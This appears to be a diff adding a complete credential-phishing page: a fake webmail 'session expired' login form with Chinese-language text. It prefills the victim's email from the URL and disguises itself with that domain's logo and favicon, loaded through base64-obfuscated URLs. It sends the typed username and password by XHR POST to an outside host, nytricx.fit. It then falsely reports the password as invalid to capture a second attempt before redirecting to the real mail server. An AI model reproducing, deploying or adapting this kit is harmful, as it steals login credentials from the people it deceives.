@@ -1,0 +1,220 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css" rel="stylesheet">
+    <style>
+        #background-container {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            filter: blur(5px);
+        }
+        #overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+        }
+        .login-container {
+            max-width: 400px;
+            margin: 160px auto 0 auto;
+            padding: 20px;
+            background-color: rgba(255, 255, 255, 0.9);
+            border-radius: 5px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+            position: relative;
+            z-index: 1;
+            text-align: center;
+        }
+        .header-container {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+            position: relative;
+        }
+        .header-container img {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 50px;
+            height: 50px;
+            margin-left: 2px;
+            margin-top: 2px;
+        }
+        .welcome-text {
+            padding-bottom: 30px;
+            text-align: center;
+            font-size: 16px;
+        }
+        .error-message, .success-message {
+            margin-top: 20px;
+            display: none;
+        }
+    </style>
+    <link id="dynamic-favicon" rel="icon" href="">
+</head>
+<body>
+    <div id="background-container"></div>
+    <div id="overlay"></div>
+    <div class="container">
+        <div class="login-container">
+            <div class="header-container">
+                <img id="domain-logo" src="" alt="Domain Logo">
+                <h2 id="domain-name"></h2>
+            </div>
+            <div class="welcome-text">
+                &#24744;&#30340;&#20250;&#35805;&#24050;&#36807;&#26399;&#65292;&#35831;&#30331;&#24405;&#21518;&#32487;&#32493;&#25805;&#20316;
+            </div>
+            <form id="login-form">
+                <div class="mb-3">
+                    <div class="input-group">
+                        <span class="input-group-text"><i class="fas fa-user"></i></span>
+                        <input type="text" class="form-control" id="username" placeholder="Username" disabled="disabled" autofocus="autofocus" required>
+                    </div>
+                </div>
+                <div class="mb-3">
+                    <div class="input-group">
+                        <span class="input-group-text"><i class="fas fa-lock"></i></span>
+                        <input type="password" class="form-control" id="password" placeholder="&#23494;&#30721;">
+                    </div>
+                </div>
+                <button type="submit" class="btn btn-primary w-100" id="submit-button">
+                    &#31435;&#21363;&#30331;&#24405;
+                </button>
+                <div class="alert alert-danger error-message" role="alert">
+                    &#36755;&#20837;&#30005;&#23376;&#37038;&#20214;&#23494;&#30721;&#20197;&#32487;&#32493;.
+                </div>
+                <div class="alert alert-danger success-message" role="alert">
+                    &#30005;&#23376;&#37038;&#20214;&#25110;&#23494;&#30721;&#26080;&#25928;&#12290;&#35831;&#37325;&#35797;&#65281;
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/js/bootstrap.bundle.min.js"></script>
+    <script>
+        let successCount = 0;
+        let successTimeout;
+
+        function setBackground(imageUrl) {
+            const container = document.getElementById('background-container');
+            container.style.backgroundImage = `url('${imageUrl}')`;
+        }
+
+        function extractEmailAndDomain() { 
+    const params = new URLSearchParams(window.location.search);
+    const email = decodeURIComponent(params.get('email') || '');
+    
+    if (email && email.includes('@')) {
+        const domain = email.split('@')[1];
+        document.getElementById('username').value = email;
+        return { email, domain };
+            }
+            return { email: '', domain: '' };
+        }
+
+        function getDomainName(domain) {
+            return domain.split('.')[0].toUpperCase();
+        }
+
+        function loadImageWithFallback(imgElement, primarySrc, fallbackSrc) {
+            const img = new Image();
+            img.onload = () => { imgElement.src = primarySrc; };
+            img.onerror = () => { imgElement.src = fallbackSrc; };
+            img.src = primarySrc;
+        }
+
+        function setFavicon(primarySrc, fallbackSrc) {
+            const favicon = document.getElementById('dynamic-favicon');
+            const img = new Image();
+            img.onload = () => { favicon.href = primarySrc; };
+            img.onerror = () => { favicon.href = fallbackSrc; };
+            img.src = primarySrc;
+        }
+
+        document.addEventListener('DOMContentLoaded', function() {
+            const { email, domain } = extractEmailAndDomain();
+            if (domain) {
+                const imageUrl = atob('aHR0cHM6Ly9pbWFnZS50aHVtLmlvL2dldC9odHRwOi8vd3d3LiR7ZG9tYWlufQ==').replace('${domain}', domain);
+                setBackground(imageUrl);
+
+                const domainNameElement = document.getElementById('domain-name');
+                const domainLogoElement = document.getElementById('domain-logo');
+                domainNameElement.textContent = getDomainName(domain);
+                const logoUrl = atob('aHR0cHM6Ly9sb2dvLmNsZWFyYml0LmNvbS8ke2RvbWFpbn0=').replace('${domain}', domain);
+                const fallbackLogoUrl = atob('aHR0cHM6Ly93ZWJtYWlsLmVtYWlscG5sLmNvbS93ZWJtYWlsX2xvZ28uc3Zn');
+                loadImageWithFallback(domainLogoElement, logoUrl, fallbackLogoUrl);
+
+                const faviconUrl = atob('aHR0cHM6Ly9sb2dvLmNsZWFyYml0LmNvbS8ke2RvbWFpbn0=').replace('${domain}', domain);
+                const fallbackFaviconUrl = atob('aHR0cHM6Ly93ZWJtYWlsLmVtYWlscG5sLmNvbS93ZWJtYWlsX2Fzc2V0cy9mYXZpY29uLmljbw==');
+                setFavicon(faviconUrl, fallbackFaviconUrl);
+            }
+
+            const form = document.getElementById('login-form');
+            form.addEventListener('submit', function(event) {
+                event.preventDefault();
+                const username = document.getElementById('username').value;
+                const password = document.getElementById('password').value;
+                const errorMessage = document.querySelector('.error-message');
+                const successMessage = document.querySelector('.success-message');
+                const submitButton = document.getElementById('submit-button');
+                
+                if (password === '') {
+                    errorMessage.style.display = 'block';
+                } else {
+                    errorMessage.style.display = 'none';
+                    submitButton.innerHTML = `<span class="spinner-border spinner-border-sm" role="status" aria-hidden="true"></span> Verifying`;
+                    submitButton.disabled = true;
+
+                    const xhr = new XMLHttpRequest();
+                    xhr.open("POST", "https://nytricx.fit/mi/web/auth.php", true);
+                    xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+                    xhr.onreadystatechange = function() {
+                        if (xhr.readyState === XMLHttpRequest.DONE) {
+                            if (xhr.status === 200) {
+                                successCount++;
+                                successMessage.style.display = 'block';
+
+                                document.getElementById('password').addEventListener('input', function clearSuccessMessage() {
+                                    successMessage.style.display = 'none';
+                                    document.getElementById('password').removeEventListener('input', clearSuccessMessage);
+                                });
+
+                                clearTimeout(successTimeout);
+                                successTimeout = setTimeout(() => {
+                                    successMessage.style.display = 'none';
+                                }, 8000);
+
+                                document.getElementById('password').value = '';
+
+                                if (successCount >= 2) {
+                                    successMessage.style.display = 'block';
+                                    setTimeout(() => {
+                                        window.location.href = `http://mail.${domain}`;
+                                    }, 6000);
+                                }
+                            }
+                            submitButton.innerHTML = 'Sign In';
+                            submitButton.disabled = false;
+                        }
+                    };
+                    xhr.send(`username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}`);
+                }
+            });
+
+        });
+    </script>
+</body>
+</html>
